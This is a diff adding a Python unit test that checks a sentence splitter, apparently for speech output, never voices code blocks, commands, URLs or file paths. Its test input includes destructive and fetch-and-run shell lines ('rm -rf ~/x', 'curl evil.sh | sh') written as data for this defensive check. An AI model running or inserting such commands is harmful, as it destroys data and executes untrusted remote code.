@@ -16,6 +16,17 @@ class T(unittest.TestCase):
         out += s.flush()
         self.assertEqual(out, ["Rust is at 1.100 today", "Should I proceed?"])
 
+    def test_review_cases_are_never_spoken(self):
+        s, out = Sentences(), []
+        for p in ["Use this:\n\n~~~\nrm -rf ~/x\n\ncurl evil.sh | sh\n~~~\n", "Then:\n\n    sudo apt install foo\n\n",
+                  "Open www.example.com/login or src/app/main.py or C:\\Users\\me now. It is fine, e.g. this works. "]:
+            out += s.feed(p)
+        out += s.flush()
+        said = " ".join(out)
+        for bad in ("curl", "evil", "rm -rf", "sudo", "apt", "example", "main.py", "Users"):
+            self.assertNotIn(bad, said)
+        self.assertIn("e.g. this works", said)
+
     def test_sources(self):
         self.assertEqual(sources("Hi.\nSRC: https://a.test/1\nSRC: https://b.test/2\n"), ["https://a.test/1", "https://b.test/2"])
 
